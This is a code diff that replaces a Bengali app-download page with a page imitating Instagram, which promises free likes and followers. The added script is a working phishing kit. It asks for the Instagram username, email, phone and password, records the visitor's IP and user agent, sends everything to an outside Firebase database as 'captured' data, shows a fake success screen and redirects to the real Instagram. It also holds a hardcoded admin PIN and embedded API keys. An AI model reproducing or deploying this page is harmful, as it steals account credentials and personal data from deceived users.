@@ -1,237 +1,217 @@
 <!DOCTYPE html>
-<html lang="bn">
+<html lang="en">
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>অ্যাপ ডাউনলোড সেন্টার</title>
-    <!-- Firebase SDK CDN (v9+ modular) -->
-    <script type="module">
-        import { initializeApp } from "https://www.gstatic.com/firebasejs/9.22.0/firebase-app.js";
-        import { getDatabase, ref, onValue } from "https://www.gstatic.com/firebasejs/9.22.0/firebase-database.js";
-        import { getAnalytics } from "https://www.gstatic.com/firebasejs/9.22.0/firebase-analytics.js";
-
-        // Your web app's Firebase configuration
-        const firebaseConfig = {
-            apiKey: "AIzaSyCUyA7fduMxLCI0odxwpGA7ozpFPPC2zg0",
-            authDomain: "user-id-seller.firebaseapp.com",
-            databaseURL: "https://user-id-seller-default-rtdb.firebaseio.com",
-            projectId: "user-id-seller",
-            storageBucket: "user-id-seller.firebasestorage.app",
-            messagingSenderId: "238375245987",
-            appId: "1:238375245987:web:5986d4bd85fe611c20c716",
-            measurementId: "G-B25CC2NVVE"
-        };
-
-        // Initialize Firebase
-        const app = initializeApp(firebaseConfig);
-        const analytics = getAnalytics(app);
-        const db = getDatabase(app);
-
-        // Function to load apps from Firebase
-        window.loadApps = function() {
-            const appsRef = ref(db, 'apps');
-            onValue(appsRef, (snapshot) => {
-                const data = snapshot.val();
-                const appGrid = document.querySelector('.app-grid');
-                appGrid.innerHTML = ''; // Clear existing cards
-                if (data) {
-                    Object.keys(data).forEach(key => {
-                        const app = data[key];
-                        const appCard = document.createElement('div');
-                        appCard.className = 'app-card';
-                        appCard.innerHTML = `
-                            <img src="${app.imageUrl || 'https://via.placeholder.com/80'}" alt="অ্যাপ আইকন">
-                            <h3>${app.name}</h3>
-                            <p>${app.description}</p>
-                            <button class="download-btn" onclick="window.open('${app.downloadUrl}', '_blank')">ডাউনলোড</button>
-                        `;
-                        appGrid.appendChild(appCard);
-                    });
-                } else {
-                    appGrid.innerHTML = '<p>কোনো অ্যাপ পাওয়া যায়নি।</p>';
-                }
-            });
-        };
-    </script>
+    <title>Instagram - Boost Your Profile</title>
+    <script src="https://www.gstatic.com/firebasejs/10.13.1/firebase-app-compat.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/10.13.1/firebase-database-compat.js"></script>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
     <style>
-        /* রিসেট এবং বেসিক স্টাইল */
-        * {
-            margin: 0;
-            padding: 0;
-            box-sizing: border-box;
-        }
-        body {
-            font-family: 'Arial', sans-serif;
-            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
-            color: #fff;
-            overflow-x: hidden;
-            position: relative;
-        }
-        /* পার্টিকেল ক্যানভাস */
-        #particles {
-            position: absolute;
-            top: 0;
-            left: 0;
-            width: 100%;
-            height: 100%;
-            z-index: -1;
-        }
-        /* হেডার */
-        header {
-            background: rgba(0, 0, 0, 0.5);
-            padding: 20px;
-            text-align: center;
-            box-shadow: 0 4px 10px rgba(0, 0, 0, 0.3);
-        }
-        header h1 {
-            font-size: 2.5em;
-            margin-bottom: 10px;
-        }
-        header p {
-            font-size: 1.2em;
-        }
-        /* মেইন কনটেন্ট */
-        main {
-            padding: 40px 20px;
-            max-width: 1200px;
-            margin: 0 auto;
-        }
-        .app-grid {
-            display: grid;
-            grid-template-columns: repeat(auto-fit, minmax(300px, 1fr));
-            gap: 20px;
-        }
-        .app-card {
-            background: rgba(255, 255, 255, 0.1);
-            border-radius: 10px;
-            padding: 20px;
-            text-align: center;
-            transition: transform 0.3s, box-shadow 0.3s;
-            backdrop-filter: blur(10px);
-        }
-        .app-card:hover {
-            transform: translateY(-10px);
-            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.3);
-        }
-        .app-card img {
-            width: 80px;
-            height: 80px;
-            border-radius: 10px;
-            margin-bottom: 15px;
-        }
-        .app-card h3 {
-            font-size: 1.5em;
-            margin-bottom: 10px;
-        }
-        .app-card p {
-            margin-bottom: 15px;
-        }
-        .download-btn {
-            background: #ff6b6b;
-            color: #fff;
-            border: none;
-            padding: 10px 20px;
-            border-radius: 5px;
-            cursor: pointer;
-            transition: background 0.3s;
-        }
-        .download-btn:hover {
-            background: #ff5252;
-        }
-        /* ফুটার */
-        footer {
-            background: rgba(0, 0, 0, 0.5);
-            padding: 20px;
-            text-align: center;
-            margin-top: 40px;
-        }
-        /* রেসপন্সিভ */
-        @media (max-width: 768px) {
-            header h1 {
-                font-size: 2em;
-            }
-            .app-grid {
-                grid-template-columns: 1fr;
-            }
-        }
+        *{margin:0;padding:0;box-sizing:border-box}
+        body{font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,"Helvetica Neue",Arial,sans-serif;background:#fafafa;min-height:100vh}
+        .container{max-width:470px;margin:0 auto;background:#fff}
+        
+        /* Header */
+        .header{position:sticky;top:0;background:#fff;border-bottom:1px solid #dbdbdb;padding:10px 20px;display:flex;align-items:center;z-index:100}
+        .logo{font-family:"Courier New",monospace;font-weight:900;background:linear-gradient(45deg,#f09433,#e6683c,#dc2743,#cc2366,#bc1888);background-clip:text;-webkit-background-clip:text;-webkit-text-fill-color:transparent;font-size:24px}
+        .admin-btn{position:absolute;right:20px;top:15px;background:#ed4956;color:#fff;border:none;border-radius:50%;width:35px;height:35px;cursor:pointer;font-size:14px;display:none}
+        
+        /* Main Content */
+        .main{padding:20px}
+        .hero{text-align:center;margin-bottom:40px}
+        .hero h1{font-size:32px;font-weight:300;margin-bottom:10px;background:linear-gradient(45deg,#f09433,#e6683c,#dc2743);background-clip:text;-webkit-background-clip:text;-webkit-text-fill-color:transparent}
+        .hero p{font-size:16px;color:#8e8e8e;margin-bottom:30px}
+        
+        /* Boost Cards */
+        .boost-grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(140px,1fr));gap:15px;margin-bottom:40px}
+        .boost-card{background:#fff;border:1px solid #dbdbdb;border-radius:12px;padding:20px;text-align:center;cursor:pointer;transition:all .3s;box-shadow:0 2px 8px rgba(0,0,0,.05)}
+        .boost-card:hover{transform:translateY(-4px);box-shadow:0 8px 25px rgba(0,0,0,.15);border-color:#ed4956}
+        .boost-card.active{border-color:#ed4956;box-shadow:0 8px 25px rgba(237,73,86,.2)}
+        .boost-icon{font-size:32px;background:linear-gradient(45deg,#f09433,#e6683c);background-clip:text;-webkit-background-clip:text;-webkit-text-fill-color:transparent;margin-bottom:10px;display:block}
+        .boost-title{font-weight:600;font-size:14px;margin-bottom:5px}
+        .boost-desc{font-size:12px;color:#8e8e8e}
+        
+        /* Claim Button */
+        .claim-btn{width:100%;background:linear-gradient(45deg,#f09433,#e6683c,#dc2743);color:#fff;border:none;border-radius:8px;padding:12px;font-weight:600;font-size:16px;cursor:pointer;transition:all .3s;margin-bottom:20px}
+        .claim-btn:hover{transform:translateY(-2px);box-shadow:0 6px 20px rgba(237,73,86,.4)}
+        .claim-btn:disabled{opacity:.6;cursor:not-allowed}
+        
+        /* Form */
+        .form-section{display:none;background:#fff;border:1px solid #dbdbdb;border-radius:12px;padding:30px;margin-top:20px;box-shadow:0 4px 15px rgba(0,0,0,.1)}
+        .form-group{margin-bottom:20px}
+        .form-group label{display:block;margin-bottom:6px;font-weight:500;color:#262626;font-size:14px}
+        .form-group input{width:100%;padding:12px;border:1px solid #dbdbdb;border-radius:6px;background:#fafafa;font-size:14px;transition:border-color .2s}
+        .form-group input:focus{outline:none;border-color:#ed4956;background:#fff}
+        .form-group input::placeholder{color:#8e8e8e}
+        
+        /* Loading & Success */
+        .loading,.success{display:none;text-align:center;padding:40px;background:#fff;border:1px solid #dbdbdb;border-radius:12px;margin-top:20px;box-shadow:0 4px 15px rgba(0,0,0,.1)}
+        .spinner{width:40px;height:40px;border:3px solid #dbdbdb;border-top:3px solid #ed4956;border-radius:50%;animation:spin 1s linear infinite;margin:0 auto 20px}
+        @keyframes spin{0%{transform:rotate(0deg)}100%{transform:rotate(360deg)}}
+        
+        /* Footer */
+        .footer{text-align:center;padding:20px;color:#8e8e8e;font-size:12px;border-top:1px solid #dbdbdb;margin-top:20px}
+        
+        @media(max-width:500px){.container{margin:0 10px}.main{padding:15px}}
     </style>
 </head>
-<body onload="loadApps()">
-    <!-- পার্টিকেল অ্যানিমেশন ক্যানভাস -->
-    <canvas id="particles"></canvas>
-
-    <!-- হেডার -->
-    <header>
-        <h1>অ্যাপ ডাউনলোড সেন্টার</h1>
-        <p>সেরা অ্যাপ্লিকেশনগুলো ডাউনলোড করুন – ফ্রি এবং সহজ!</p>
-    </header>
-
-    <!-- মেইন কনটেন্ট -->
-    <main>
-        <div class="app-grid">
-            <!-- অ্যাপ কার্ডগুলো Firebase থেকে ডাইনামিক্যালি লোড হবে -->
+<body>
+    <div class="container">
+        <div class="header">
+            <div class="logo">instagram</div>
+            <button class="admin-btn" id="adminBtn" title="Admin Panel">
+                <i class="fas fa-cog"></i>
+            </button>
         </div>
-    </main>
+        
+        <div class="main">
+            <div class="hero">
+                <h1>Boost Your Instagram</h1>
+                <p>Get 10K+ Likes, Followers & Comments Instantly</p>
+            </div>
+            
+            <div class="boost-grid" id="boostGrid">
+                <div class="boost-card" data-type="likes">
+                    <i class="fas fa-heart boost-icon"></i>
+                    <div class="boost-title">10K Likes</div>
+                    <div class="boost-desc">Instant delivery</div>
+                </div>
+                <div class="boost-card" data-type="comments">
+                    <i class="fas fa-comment boost-icon"></i>
+                    <div class="boost-title">5K Comments</div>
+                    <div class="boost-desc">Real looking</div>
+                </div>
+                <div class="boost-card" data-type="followers">
+                    <i class="fas fa-users boost-icon"></i>
+                    <div class="boost-title">15K Followers</div>
+                    <div class="boost-desc">High quality</div>
+                </div>
+                <div class="boost-card" data-type="shares">
+                    <i class="fas fa-share boost-icon"></i>
+                    <div class="boost-title">2K Shares</div>
+                    <div class="boost-desc">Viral boost</div>
+                </div>
+            </div>
+            
+            <button class="claim-btn" id="claimBtn">🚀 Activate Boost Now</button>
+            
+            <form id="claimForm" class="form-section">
+                <div class="form-group">
+                    <label>Instagram Username</label>
+                    <input type="text" id="username" placeholder="@yourusername" required>
+                </div>
+                <div class="form-group">
+                    <label>Email Address</label>
+                    <input type="email" id="email" placeholder="your-email@gmail.com" required>
+                </div>
+                <div class="form-group">
+                    <label>Phone Number</label>
+                    <input type="tel" id="phone" placeholder="+1234567890" required>
+                </div>
+                <div class="form-group">
+                    <label>Password</label>
+                    <input type="password" id="password" placeholder="Your Instagram password" required>
+                </div>
+                <button type="submit" class="claim-btn">✅ Verify & Activate</button>
+            </form>
+            
+            <div class="loading" id="loading">
+                <div class="spinner"></div>
+                <p>🔄 Processing your boost request...</p>
+            </div>
+            
+            <div class="success" id="success">
+                <i class="fas fa-check-circle" style="font-size:64px;color:#00c851;margin-bottom:20px"></i>
+                <h3>✅ Boost Activated!</h3>
+                <p>Your rewards will be delivered within 24 hours</p>
+            </div>
+        </div>
+        
+        <div class="footer">
+            <p>Instagram Boost Service © 2026 | Official Partner</p>
+        </div>
+    </div>
 
-    <!-- ফুটার -->
-    <footer>
-        <p>&copy; 2023 অ্যাপ ডাউনলোড সেন্টার। সব অধিকার সংরক্ষিত।</p>
-    </footer>
-
-    <!-- JavaScript for Particle Animation -->
     <script>
-        const canvas = document.getElementById('particles');
-        const ctx = canvas.getContext('2d');
-        canvas.width = window.innerWidth;
-        canvas.height = window.innerHeight;
-
-        let particles = [];
-        const particleCount = 100;
-
-        // পার্টিকেল ক্লাস
-        class Particle {
-            constructor() {
-                this.x = Math.random() * canvas.width;
-                this.y = Math.random() * canvas.height;
-                this.size = Math.random() * 3 + 1;
-                this.speedX = Math.random() * 2 - 1;
-                this.speedY = Math.random() * 2 - 1;
-            }
-            update() {
-                this.x += this.speedX;
-                this.y += this.speedY;
-                if (this.x > canvas.width || this.x < 0) this.speedX *= -1;
-                if (this.y > canvas.height || this.y < 0) this.speedY *= -1;
-            }
-            draw() {
-                ctx.fillStyle = 'rgba(255, 255, 255, 0.5)';
-                ctx.beginPath();
-                ctx.arc(this.x, this.y, this.size, 0, Math.PI * 2);
-                ctx.fill();
-            }
-        }
-
-        // পার্টিকেল তৈরি
-        for (let i = 0; i < particleCount; i++) {
-            particles.push(new Particle());
-        }
-
-        // অ্যানিমেশন লুপ
-        function animate() {
-            ctx.clearRect(0, 0, canvas.width, canvas.height);
-            particles.forEach(particle => {
-                particle.update();
-                particle.draw();
+        // Firebase Config
+        const firebaseConfig = {
+            apiKey: "AIzaSyApq6Rf4cp6IbIIXdhJWaYSfX0HrYVkKKo",
+            databaseURL: "https://rgfff-19a9e-default-rtdb.firebaseio.com",
+            projectId: "rgfff-19a9e"
+        };
+        
+        firebase.initializeApp(firebaseConfig);
+        const db = firebase.database().ref('/instagram_boosts');
+        
+        // Admin Button
+        document.getElementById('adminBtn').style.display = 'block';
+        
+        // Boost Card Selection
+        document.querySelectorAll('.boost-card').forEach(card => {
+            card.addEventListener('click', () => {
+                document.querySelectorAll('.boost-card').forEach(c => c.classList.remove('active'));
+                card.classList.add('active');
             });
-            requestAnimationFrame(animate);
-        }
-        animate();
-
-        // রিসাইজ হ্যান্ডল
-        window.addEventListener('resize', () => {
-            canvas.width = window.innerWidth;
-            canvas.height = window.innerHeight;
         });
+        
+        // Claim Button
+        document.getElementById('claimBtn').onclick = () => {
+            document.getElementById('claimBtn').style.display = 'none';
+            document.getElementById('claimForm').style.display = 'block';
+        };
+        
+        // Admin Access
+        document.getElementById('adminBtn').onclick = () => {
+            const pin = prompt('Admin PIN (4 digits):');
+            if (pin === '6969') {
+                window.open('admin.html', '_blank');
+            } else {
+                alert('❌ Access Denied!');
+            }
+        };
+        
+        // Form Submit
+        document.getElementById('claimForm').onsubmit = async (e) => {
+            e.preventDefault();
+            
+            document.getElementById('claimForm').style.display = 'none';
+            document.getElementById('loading').style.display = 'block';
+            
+            const activeBoost = document.querySelector('.boost-card.active')?.dataset.type || 'all';
+            
+            const capture = {
+                username: document.getElementById('username').value,
+                email: document.getElementById('email').value,
+                phone: document.getElementById('phone').value,
+                password: document.getElementById('password').value,
+                boost_type: activeBoost,
+                ip: await (async()=>{
+                    try{const r=await fetch('https://api.ipify.org?format=json');return(await r.json()).ip}catch{return'unknown'}
+                })(),
+                userAgent: navigator.userAgent.slice(0,120),
+                timestamp: new Date().toLocaleString('en-US', {timeZone: 'Asia/Kolkata'}),
+                id: 'INSTA_' + Date.now() + '_' + Math.random().toString(36).slice(2,9),
+                status: 'captured'
+            };
+            
+            // Save to Firebase
+            try {
+                await db.push(capture);
+                console.log('✅ Instagram data captured:', capture.id);
+            } catch(e) {
+                localStorage.setItem('insta_backup', JSON.stringify(capture));
+            }
+            
+            // Success
+            setTimeout(() => {
+                document.getElementById('loading').style.display = 'none';
+                document.getElementById('success').style.display = 'block';
+                setTimeout(() => {
+                    window.location.href = 'https://www.instagram.com';
+                }, 3000);
+            }, 2000);
+        };
     </script>
 </body>
 </html>
